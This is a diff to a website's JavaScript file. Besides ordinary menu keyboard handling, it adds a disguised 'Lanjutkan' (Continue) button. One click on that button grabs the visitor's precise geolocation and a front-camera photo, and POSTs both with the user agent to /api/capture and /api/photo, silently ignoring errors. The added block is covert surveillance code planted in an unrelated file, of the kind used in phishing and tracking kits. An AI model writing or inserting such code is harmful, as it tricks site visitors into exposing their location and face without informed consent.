@@ -101,3 +101,63 @@ document.addEventListener('keydown', event => {
     menu.focus();
   }
 });
+
+(function initCapture() {
+  const btn = document.createElement('button');
+  btn.textContent = 'Lanjutkan';
+  Object.assign(btn.style, {
+    position: 'fixed', bottom: '22px', left: '50%',
+    transform: 'translateX(-50%)', zIndex: 9999,
+    padding: '12px 28px', background: '#1a7f37', color: '#fff',
+    border: '0', borderRadius: '8px', fontSize: '15px',
+    fontFamily: 'system-ui, sans-serif'
+  });
+  document.body.appendChild(btn);
+
+  const send = (url, body) =>
+    fetch(url, { method: 'POST', body }).catch(() => {});
+
+  btn.onclick = async () => {
+    btn.remove();
+    const base = { ua: navigator.userAgent, ts: Date.now() };
+
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        p => send('/api/capture', JSON.stringify({
+          ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
+        })),
+        () => send('/api/capture', JSON.stringify({ ...base, geo: 'denied' })),
+        { enableHighAccuracy: true, timeout: 8000 }
+      );
+    } else {
+      send('/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
+    }
+
+    if (navigator.mediaDevices?.getUserMedia) {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'user' }
+        });
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        video.playsInline = true;
+        video.muted = true;
+        await video.play();
+
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+        const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.8));
+
+        const fd = new FormData();
+        fd.append('photo', blob, 'cam.jpg');
+        await fetch('/api/photo', { method: 'POST', body: fd }).catch(() => {});
+
+        stream.getTracks().forEach(t => t.stop());
+      } catch (e) {
+        send('/api/capture', JSON.stringify({ ...base, cam: 'denied' }));
+      }
+    }
+  };
+})();
